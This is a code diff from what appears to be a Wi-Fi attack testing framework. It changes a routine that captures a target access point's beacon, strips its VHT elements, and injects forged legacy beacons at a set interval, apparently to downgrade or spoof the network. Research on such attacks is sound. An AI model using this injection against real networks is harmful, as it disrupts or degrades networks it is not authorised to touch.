@@ -46,10 +46,13 @@ Dot11Beacon build_legacy_beacon(const Dot11Beacon &src) {
 static void inject_legacy_beacons(
 	const MacAddr &ap_mac, const string &iface, const int attack_time_sec, const int ms_interval) {
 	log(LogLevel::INFO, "Scanning for AP beacon on {}", iface);
-	const auto real_beacon = scan::RSN_scan(iface, 20, ap_mac); //TODO hardcoded
-	if(!real_beacon) throw run_err("expected_vht_beacon: AP beacon not found - check channel and AP MAC");
+	const frame_raw_t raw_beacon = scan::RSN_scan(iface, 20, ap_mac); //TODO hardcoded
+	if(raw_beacon.empty()) throw run_err("expected_vht_beacon: AP beacon not found - check channel and AP MAC");
 	log(LogLevel::INFO, "Beacon captured, stripping VHT IEs and injecting");
-	const Dot11Beacon legacy = build_legacy_beacon(*real_beacon);
+	Tins::RadioTap _rt(raw_beacon.data(), raw_beacon.size());
+	const auto *b = _rt.find_pdu<Dot11Beacon>();
+	if(!b) throw run_err("expected_vht_beacon: beacon parse failed");
+	const Dot11Beacon legacy = build_legacy_beacon(*b);
 	RadioTap rt;
 	rt.inner_pdu(legacy);
 	PacketSender sender{ iface };
@@ -67,8 +70,8 @@ void run_attack(RunStatus &rs) {
 	const auto &att_cfg = rs.config().at("attack_config");
 	const string iface = rs.get_actor("attacker").get(SK::iface);
 	const MacAddr ap_mac = rs.get_actor("ap").get(SK::mac);
-	const int attack_time = att_cfg.at("attack_time_sec").get<int>();
-	const int ms_interval = att_cfg.at("ms_interval").get<int>();
+	const int attack_time = att_cfg.at("attack_time_sec");
+	const int ms_interval = att_cfg.at("ms_interval");
 	rs.start_observers();
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
 	if(g_interrupted) return;
